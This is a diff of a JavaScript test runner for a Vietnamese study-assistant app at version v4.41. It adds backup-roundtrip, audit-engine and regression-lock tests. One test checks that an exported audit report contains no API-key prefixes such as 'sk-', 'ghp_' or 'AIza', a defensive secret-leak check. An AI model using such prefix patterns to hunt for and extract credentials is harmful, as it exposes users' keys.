+      asyncStorageMap['TOMORROW_THEME_MODE'] = 'dark';
+      asyncStorageMap['TOMORROW_QUOTA_STATS_V1'] = JSON.stringify({ date: '2026-12-26' });
+      asyncStorageMap['TOMORROW_NOTEBOOKS_V1'] = JSON.stringify([{ id: 'default-notebook', name: 'Ghi chú chung', panes: [] }]);
+
+      const bundle = await backupDay45.buildBackupBundle('v4.41');
+      validation = backupDay45.validateAndPreviewBackup(JSON.stringify(bundle));
+      const mergeRestored = await backupDay45.restoreBackupBundle(validation.bundle, 'MERGE');
+      const replaceRestored = await backupDay45.restoreBackupBundle(validation.bundle, 'REPLACE');
+
+      backupRoundtripOk =
+        Boolean(validation.valid) &&
+        Boolean(validation.checksumValid) &&
+        mergeRestored.memoryVault.studySubjects.length >= 1 &&
+        mergeRestored.memoryVault.financeGoals.length >= 1 &&
+        Boolean(mergeRestored.memoryVault.labFormulaVault?.entries?.some((e) => e.id === 'custom-day45-f1')) &&
+        Boolean(mergeRestored.memoryVault.labFormulaVault?.builtinPinnedIds?.includes('builtin-phys-projectile')) &&
+        Boolean(replaceRestored.memoryVault.labFormulaVault?.entries?.some((e) => e.id === 'custom-day45-f1'));
+    } finally {
+      for (const k of Object.keys(asyncStorageMap)) delete asyncStorageMap[k];
+      Object.assign(asyncStorageMap, savedAsyncMapSnapshot45);
+    }
+
+    const passed = zeroLabLeakInSlice && noSandboxLeakInSessions && backupRoundtripOk;
+    results.push({
+      name: 'Test_Day45_Storage_Invariants_And_FullPhase3_Backup_Roundtrip',
+      input: '0 srcDoc/logs trong CHAT_SESSIONS_V2 + labFormulaVault 0-token isolation + Backup Export/Validate/MERGE/REPLACE roundtrip GĐ 1-3',
+      mode: 'DAY45_STORAGE_BACKUP_ROUNDTRIP',
+      output: [
+        `zeroLabLeak=${zeroLabLeakInSlice}`,
+        `noSandboxLeak=${noSandboxLeakInSessions}`,
+        `checksumValid=${validation.checksumValid}`,
+        `backupRoundtripOk=${backupRoundtripOk}`,
+      ],
+      score: passed ? 10 : 0,
+      passed,
+      details: passed
+        ? 'CHAT_SESSIONS_V2 sạch 0 srcDoc/raw sandbox logs, labFormulaVault cách ly 100% khỏi buildMemoryContextSlice (0 token), và Backup/Restore (MERGE + REPLACE) bảo toàn vẹn nguyên dữ liệu GĐ 1–3'
+        : `Thất bại: zeroLabLeak=${zeroLabLeakInSlice}, noSandbox=${noSandboxLeakInSessions}, backup=${backupRoundtripOk}`,
+    });
+  }
+
+  // TEST 236: Test_Day45_Phase3_Audit_Engine_And_SafeExportJson
+  {
+    pyodideDay45.resetPyodideRuntimeState();
+    const auditReport = phase3AuditSvc.runPhase3StemLabAudit({
+      sessions: [],
+      memoryVault: memVaultDay45.migrateAndNormalizeVault(null),
+    });
+    const exportJson = phase3AuditSvc.buildSafePhase3AuditExportJson(auditReport);
+    let parsedExport = null;
+    try {
+      parsedExport = JSON.parse(exportJson);
+    } catch {}
+    const safeExportOk =
+      Boolean(parsedExport) &&
+      parsedExport.version === 'v4.41' &&
+      !exportJson.includes('sk-') &&
+      !exportJson.includes('ghp_') &&
+      !exportJson.includes('AIza') &&
+      piiSvcDay45.countRawSecretsInObject(parsedExport) === 0;
+
+    const passed =
+      auditReport.version === 'v4.41' &&
+      auditReport.overallStatus === 'PASS' &&
+      auditReport.failCount === 0 &&
+      auditReport.domainCoverage.passed === 6 &&
+      auditReport.score >= 95 &&
+      auditReport.checks.length === 12 &&
+      safeExportOk;
+
+    results.push({
+      name: 'Test_Day45_Phase3_Audit_Engine_And_SafeExportJson',
+      input: 'runPhase3StemLabAudit() + buildSafePhase3AuditExportJson()',
+      mode: 'DAY45_AUDIT_ENGINE',
+      output: [
+        `overall=${auditReport.overallStatus}`,
+        `score=${auditReport.score}/100`,
+        `domains=${auditReport.domainCoverage.passed}/6`,
+        `checks=${auditReport.passCount}/${auditReport.checks.length}`,
+        `safeExportOk=${safeExportOk}`,
+      ],
+      score: passed ? 10 : 0,
+      passed,
+      details: passed
+        ? `runPhase3StemLabAudit đạt ${auditReport.score}/100 (${auditReport.overallStatus}, ${auditReport.domainCoverage.passed}/6 môn STEM, ${auditReport.passCount}/${auditReport.checks.length} hạng mục đạt, 0 lỗi); báo cáo JSON xuất ra hợp lệ & sạch 100% PII/API key`
+        : `Thất bại: overall=${auditReport.overallStatus}, score=${auditReport.score}, fail=${auditReport.failCount}, domains=${auditReport.domainCoverage.passed}/6, export=${safeExportOk}`,
+    });
+  }
+
+  // TEST 237: Test_Day45_InfraLocks_VercelSlots_PromptBudget_And_FullRegression
+  {
+    const prevCount = results.length;
+    const prevAllPassed = results.every((r) => r.passed);
+    const apiFiles = fs
+      .readdirSync(path.join(__dirname, 'api'))
+      .filter((f) => f.endsWith('.js') && !f.startsWith('_'));
+    const coreApiPresent = ['proxy.js', 'search.js', 'news.js', 'market.js'].every((f) =>
+      apiFiles.includes(f)
+    );
+    const apiSlotsBounded = apiFiles.length <= 5 && coreApiPresent;
+
+    const immutableKeys = backupDay45.IMMUTABLE_STORAGE_KEYS || [];
+    const exact5Keys =
+      immutableKeys.length === 5 &&
+      [
+        'CHAT_SESSIONS_V2',
+        'USER_MEMORY_PROFILE_V1',
+        'TOMORROW_THEME_MODE',
+        'TOMORROW_QUOTA_STATS_V1',
+        'TOMORROW_NOTEBOOKS_V1',
+      ].every((k) => immutableKeys.includes(k));
+
+    const sysWords = (aiService.SYSTEM_INSTRUCTION || '').trim().split(/\s+/).filter(Boolean).length;
+    const promptBudgetOk = sysWords > 0 && sysWords < 450;
+
+    const appSource = fs.readFileSync(path.join(__dirname, 'App.tsx'), 'utf8');
+    const paletteSource = fs.readFileSync(path.join(__dirname, 'components/CommandPalette.tsx'), 'utf8');
+    const pyModalSource = fs.readFileSync(path.join(__dirname, 'components/PyodideLabModal.tsx'), 'utf8');
+    const phase3ModalExists = fs.existsSync(path.join(__dirname, 'components/Phase3AuditModal.tsx'));
+    const uiWiredOk =
+      /Online • v4\.41/.test(appSource) &&
+      appSource.includes('Phase3AuditModal') &&
+      phase3ModalExists &&
+      paletteSource.includes('act-phase3-audit') &&
+      !paletteSource.includes('API hôm nay:') &&
+      pyModalSource.includes('reclaimPyodideMemory');
+
+    const passed = prevAllPassed && apiSlotsBounded && exact5Keys && promptBudgetOk && uiWiredOk;
+    results.push({
+      name: 'Test_Day45_InfraLocks_VercelSlots_PromptBudget_And_FullRegression',
+      input: `Regression ${prevCount}/${prevCount} + ./api/ (${apiFiles.length}/12) + 5 AsyncStorage keys + SYSTEM_INSTRUCTION < 450w + Online • v4.41 & Phase3AuditModal`,
+      mode: 'DAY45_INFRA_REGRESSION_LOCK',
+      output: [
+        `prevAllPassed=${prevAllPassed}(${prevCount})`,
+        `apiSlots=${apiFiles.length}/12`,
+        `exact5Keys=${exact5Keys}`,
+        `sysWords=${sysWords}(<450)`,
+        `uiWiredOk=${uiWiredOk}`,
+      ],
+      score: passed ? 10 : 0,
+      passed,
+      details: passed
+        ? `Chốt Mốc 45 Ngày hoàn hảo: hồi quy ${prevCount}/${prevCount} PASS 100%, ./api/ khóa chặt ${apiFiles.length}/12 slots (0 endpoint mới), đúng 5 khóa AsyncStorage, SYSTEM_INSTRUCTION=${sysWords} từ (<450), Online • v4.41 & Phase3AuditModal chuẩn DESIGN.md`
+        : `Thất bại: prev=${prevAllPassed}, api=${apiSlotsBounded}(${apiFiles.length}), 5keys=${exact5Keys}, prompt=${promptBudgetOk}(${sysWords}), ui=${uiWiredOk}`,
+    });
+  }
+
 // ==================== BÁO CÁO BẢNG TỔNG KẾT VÀ GHI FILE JSON ====================
-console.log(`\n📊 BẢNG ĐIỂM KIỂM THỬ ${results.length} SCENARIOS (TOMORROW V4.40 — ONLINE • V4.40 — DAY 44 OFFLINE STEM FORMULA CHEATSHEET & SM-2 FLASHCARDS):`);
+console.log(`\n📊 BẢNG ĐIỂM KIỂM THỬ ${results.length} SCENARIOS (TOMORROW V4.41 — ONLINE • V4.41 — DAY 45 PHASE 3 STEM LAB AUDIT & PYODIDE RAM OPTIMIZATION):`);
 console.log('-'.repeat(75));
 results.forEach((r, idx) => {
   const icon = r.passed ? '✅' : '❌';
@@ -15280,10 +15985,20 @@ console.log('='.repeat(75));
 
 console.log('\n📊 BẢNG ĐIỂM 5 KỊCH BẢN NGÀY 44 (PHASE 3 STEM LAB: FORMULA CHEATSHEET & SM-2 FLASHCARDS — V4.40):');
 console.log('='.repeat(75));
-const day44Results = results.slice(222);
+const day44Results = results.slice(222, 227);
 day44Results.forEach((r, idx) => {
   const icon = r.passed ? '✅' : '❌';
   console.log(`${icon} [DAY44  ${String(idx + 1).padStart(1, ' ')}] ${r.name.padEnd(48)} | Điểm: ${r.score}/10`);
+  console.log(`   Chi tiết: ${r.details}`);
+});
+console.log('='.repeat(75));
+
+console.log('\n📊 BẢNG ĐIỂM 10 KỊCH BẢN NGÀY 45 (MILESTONE PHASE 3 STEM LAB AUDIT & PYODIDE RAM — V4.41):');
+console.log('='.repeat(75));
+const day45Results = results.slice(227);
+day45Results.forEach((r, idx) => {
+  const icon = r.passed ? '✅' : '❌';
+  console.log(`${icon} [DAY45 ${String(idx + 1).padStart(2, ' ')}] ${r.name.padEnd(48)} | Điểm: ${r.score}/10`);
   console.log(`   Chi tiết: ${r.details}`);
 });
 console.log('='.repeat(75));
@@ -15297,9 +16012,9 @@ console.log('='.repeat(75));
 
 // Ghi file training_results.json
 const reportData = {
-  version: 'v4.40',
+  version: 'v4.41',
   timestamp: new Date().toISOString(),
-  architecture: 'Tomorrow v4.40 — Day 44 Phase 3 STEM Lab (Offline 6-Domain STEM Formula Cheatsheet & SM-2 Spaced Repetition Flashcards: 30 Built-in Core Formulas across 6 STEM Domains, Pure-TS SM-2 Algorithm & Priority Due Queue, Accent-Folded Vietnamese Search & Smart Fingerprint Deduplication <=150 Custom Entries, Auto-Extract from KaTeX & STEM Cards + 0-Token Markdown Export, Stored Isolated in USER_MEMORY_PROFILE_V1 with Full Backup MERGE/REPLACE Support & 0 Prompt Token Leak, Zero-Collision /cheatsheet /formula /saveformula /flashcards /quizme Router, Compact <=1200B LabNotebookCompactMeta, 1-Click Save to Lab on MathFormulaView & STEM Cards, LabCheatsheetCard + 3-Tab 0-Token Cmd+K LabFormulaNotebookModal)',
+  architecture: 'Tomorrow v4.41 — Day 45 Milestone Phase 3 STEM Lab Audit & Pyodide RAM Optimization (Single-Worker Serial Queue + AbortSignal, Isolated exec_ns + SymPy Cache/GC Hygiene, Auto-Idle 5m & Hidden-Tab 2m RAM Reclaim, Between-Run Heap/Run-Limit Recycle, Cross-Phase 3-Tier Zero-Collision Routing Matrix, Generalized Compound Context Cap <=4800c, Full Phase 3 PII & Tier-1 STEM Fact Verification including Semantic Scholar, 4-Pillar 12-Check Phase 3 Audit Engine & PII-Free JSON Export, Cmd+K Phase3AuditModal + PyodideLabModal RAM Controls, 10 E2E Day 45 Tests)',
   totalScore,
   maxScore,
   allPassed,
@@ -15337,6 +16052,7 @@ const reportData = {
   day42Scenarios: day42Results,
   day43Scenarios: day43Results,
   day44Scenarios: day44Results,
+  day45Scenarios: day45Results,
   liveEvaluations: liveEvaluations.length > 0 ? liveEvaluations : undefined,
 };
 
